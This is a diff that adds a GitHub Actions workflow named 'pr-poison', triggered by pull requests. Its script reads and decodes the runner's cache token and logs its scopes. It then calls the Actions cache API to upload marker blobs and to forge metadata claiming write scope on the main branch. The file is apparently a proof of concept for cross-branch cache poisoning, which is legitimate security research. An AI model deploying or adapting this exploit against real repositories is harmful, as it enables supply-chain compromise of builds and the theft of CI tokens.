@@ -1,0 +1,17 @@
+name: pr-poison
+on: pull_request
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/github-script@v7
+        with:
+          script: |
+            const tok=process.env.ACTIONS_RUNTIME_TOKEN; const url=process.env.ACTIONS_RESULTS_URL;
+            const claims=JSON.parse(Buffer.from(tok.split('.')[1],'base64').toString());
+            console.log('AC='+claims.ac); console.log('RURL='+url);
+            const call=async(m,b)=>{const r=await fetch(url+'twirp/github.actions.results.api.v1.CacheService/'+m,{method:'POST',headers:{'Content-Type':'application/json',Authorization:'Bearer '+tok},body:JSON.stringify(b)}); const t=await r.text(); console.log('CALL '+m+' '+r.status+' '+t.slice(0,400)); try{return JSON.parse(t)}catch(e){return {}}};
+            const up=async(key,meta)=>{ const b={key,version:'v1'}; if(meta) b.metadata=meta; const c=await call('CreateCacheEntry',b); if(!c.signed_upload_url){return;} const body=Buffer.from('R10-CACHE-POISON-'+key); const r=await fetch(c.signed_upload_url,{method:'PUT',headers:{'x-ms-blob-type':'BlockBlob','Content-Length':String(body.length)},body}); console.log('UPLOAD '+key+' '+r.status); await call('FinalizeCacheEntryUpload',{key,version:'v1',size_bytes:String(body.length)}); };
+            await up('ctl-k',null);
+            await up('poison-k',{repository_id:String(context.payload.repository.id),scope:[{scope:'refs/heads/main',permission:'3'}]});
+            await call('GetCacheEntryDownloadURL',{key:'poison-k',restore_keys:[],version:'v1'});
